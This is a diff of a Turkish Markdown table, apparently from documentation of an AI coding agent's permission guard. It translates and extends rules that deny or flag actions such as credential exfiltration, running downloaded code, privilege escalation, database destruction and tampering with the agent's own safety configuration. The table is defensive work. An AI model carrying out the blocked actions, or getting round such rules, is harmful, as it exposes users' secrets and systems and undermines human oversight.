-| `secret-exposure` | deny | evet | Credentials'ı okuma veya kopyalama. |
-| `credential-exfiltration` | deny | hayır | Secrets veya private files'ı makine dışına gönderme. |
-| `remote-code-execution` | deny | evet | İnternetten indirilen code'u çalıştırma. |
-| `privilege-escalation` | deny | evet | Elevated privileges ile çalıştırma. |
-| `database-destruction` | deny | evet | Veritabanı verileri yok etme veya toplu değiştirme. |
-| `read-outside-workspace` | instruct | evet | Proje dışındaki files'ı okuma. |
-| `agent-config-tampering` | deny | hayır | Ajan'ın kendi safety configuration'ını değiştirme. |
-| `system-modification` | instruct | evet | Sistem'i proje dışında değiştirme. |
-| `env-secrets-dump` | instruct | evet | Environment secrets'i yazdırma. |
-| `external-destructive-action` | deny | evet | External tool aracılığıyla tersine çevrilmez bir action. |
-| `external-data-egress` | instruct | evet | Private data'yı external tool'a gönderme. |
+| `destructive-deletion` | deny | evet | Yeniden oluşturulamayan verileri kalıcı olarak silme. |
+| `production-infra-change` | deny | evet | Canlı altyapıyı değiştirme. |
+| `git-history-rewrite` | deny | evet | Paylaşılan git tarihini yeniden yazma veya atma. |
+| `push-to-protected-branch` | instruct | evet | Korumalı branşe doğrudan itme. |
+| `commit-on-protected-branch` | instruct | evet | Korumalı branşe doğrudan taahhüt yapma. |
+| `secret-exposure` | deny | evet | Kimlik bilgilerini okuma veya kopyalama. |
+| `credential-exfiltration` | deny | hayır | Gizli bilgileri veya özel dosyaları makineden gönderme. |
+| `remote-code-execution` | deny | evet | İnternetten indirilen kod çalıştırma. |
+| `privilege-escalation` | deny | evet | Yükseltilmiş ayrıcalıklarla çalıştırma. |
+| `database-destruction` | deny | evet | Veritabanı verilerini yok etme veya toplu değiştirme. |
+| `read-outside-workspace` | instruct | evet | Proje dışındaki dosyaları okuma. |
+| `agent-config-tampering` | deny | hayır | Aracının kendi güvenlik yapılandırmasını değiştirme. |
+| `system-modification` | instruct | evet | Sistemi proje dışında değiştirme. |
+| `env-secrets-dump` | instruct | evet | Ortam gizlilerini yazdırma. |
+| `external-destructive-action` | deny | evet | Dış araç üzerinden geri alınamaz bir eylem. |
+| `external-data-egress` | instruct | evet | Özel verileri harici araca gönderme. |
